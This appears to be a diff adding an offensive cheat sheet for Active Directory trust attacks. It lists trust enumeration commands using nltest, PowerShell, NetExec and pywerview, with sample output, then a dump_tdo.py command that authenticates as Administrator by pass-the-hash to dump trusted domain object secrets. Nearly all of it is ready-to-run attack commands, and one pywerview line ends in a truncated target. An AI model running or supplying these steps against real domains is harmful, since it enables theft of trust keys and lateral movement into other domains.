@@ -1,0 +1,11 @@
+nltest /trusted_domains
+([System.DirectoryServices.ActiveDirectory.Domain]::GetCurrentDomain()).GetAllTrustRelationships()
+SourceName          TargetName                    TrustType      TrustDirection
+----------          ----------                    ---------      --------------
+domainA.local      domainB.local                  TreeRoot       Bidirectional
+nxc ldap <ip> -u <user> -p <pass> -M enum_trusts
+python3 pywerview.py get-adobject -u user -p 'Password123!' -w domain.lab -t trustobj.domain.lab -a 'CN=Configuration,DC=domain,DC=lab' --custom-filter '(&(name=NTDS Settings))' --attributes objectguid distinguishedname
+objectguid:              {79a82840-4173-4402-8202-77c27639f2f2}
+python3 pywerview.py get-netdomaintrust -u user -p 'Password123!' -w domain.lab -t trustobj.
+objectguid:             {d0547ff6-8f3f-462c-9f2d-11c427320691}
+python dump_tdo.py -u Administrator -d domain.lab -t trustobj.domain.lab --hashes <HASH> --tdo-guid d0547ff6-8f3f-462c-9f2d-11c427320691  --dsa-guid 79a82840-4173-4402-8202-77c27639f2f2 --debug
